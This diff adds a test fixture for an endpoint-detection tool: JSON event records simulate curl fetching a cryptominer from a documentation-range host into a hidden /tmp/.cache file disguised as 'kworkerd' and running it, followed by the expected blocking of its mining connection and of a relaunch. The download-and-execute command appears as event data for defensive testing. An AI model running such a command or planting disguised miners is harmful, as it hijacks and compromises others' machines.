@@ -1,0 +1,12 @@
+# curl drops a cryptominer into /tmp/.cache and runs it. The fresh binary is put on the
+# exec deny-list by inode, so a second launch is refused even from another shell.
+# expect: EDR-1004 EDR-1005 EDR-1701 EDR-1802
+# expect-kernel: block_exec dev=2049 ino=424242, restrict pid=4002 flags=0x3, block_dest 198.51.100.7
+{"ts_ms":1796200000000,"pid":4001,"tgid":4001,"ppid":4000,"uid":1000,"gid":1000,"euid":1000,"comm":"curl","kind":"exec","filename":"/usr/bin/curl","args":["curl","-so","/tmp/.cache/kworkerd","http://198.51.100.7/k"],"dev":2049,"ino":6666,"mtime":1700000000}
+{"ts_ms":1796200000100,"pid":4001,"tgid":4001,"ppid":4000,"uid":1000,"gid":1000,"euid":1000,"comm":"curl","kind":"connect","daddr":"198.51.100.7","dport":80,"proto":"tcp"}
+{"ts_ms":1796200000900,"pid":4001,"tgid":4001,"ppid":4000,"uid":1000,"gid":1000,"euid":1000,"comm":"curl","kind":"exit","exit_code":0}
+{"ts_ms":1796200001000,"pid":4000,"tgid":4000,"ppid":3990,"uid":1000,"gid":1000,"euid":1000,"comm":"bash","kind":"fork","child_tgid":4002}
+{"ts_ms":1796200001010,"pid":4002,"tgid":4002,"ppid":4000,"uid":1000,"gid":1000,"euid":1000,"comm":"kworkerd","kind":"exec","filename":"/tmp/.cache/kworkerd","args":["/tmp/.cache/kworkerd","--donate-level","1"],"dev":2049,"ino":424242,"mtime":1796199981,"flags":{"untrusted_dir":true}}
+{"ts_ms":1796200001200,"pid":4002,"tgid":4002,"ppid":4000,"uid":1000,"gid":1000,"euid":1000,"comm":"kworkerd","verdict":"denied","reason":"restricted","kind":"connect","daddr":"198.51.100.7","dport":3333,"proto":"tcp"}
+{"ts_ms":1796200005000,"pid":4100,"tgid":4100,"ppid":3990,"uid":1000,"gid":1000,"euid":1000,"comm":"bash","kind":"fork","child_tgid":4003}
+{"ts_ms":1796200005010,"pid":4003,"tgid":4003,"ppid":4100,"uid":1000,"gid":1000,"euid":1000,"comm":"bash","verdict":"denied","reason":"blocked_exe","kind":"exec","filename":"/tmp/.cache/kworkerd","dev":2049,"ino":424242}
